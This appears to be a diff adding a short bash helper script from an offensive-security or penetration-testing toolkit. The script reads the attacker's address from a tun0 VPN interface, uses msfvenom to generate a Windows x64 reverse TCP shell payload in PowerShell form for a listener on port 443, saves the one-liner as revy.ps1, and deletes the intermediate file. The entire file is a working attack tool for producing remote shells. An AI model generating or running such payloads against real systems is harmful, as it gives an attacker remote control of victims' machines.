@@ -1,0 +1,8 @@
+#!/bin/bash
+lhost=${1:-$(ip a show tun0 | awk '/inet / {print $2}' | cut -d / -f 1)}
+lport=${2:-"443"}
+
+echo "Creating revy.ps1 for listener at $lhost:$lport..."
+msfvenom -p windows/x64/shell_reverse_tcp LHOST="$lhost" LPORT="$lport" -f psh-cmd -a x64 -o revy.bat
+grep -o 'powershell.*$' revy.bat > revy.ps1
+rm revy.bat
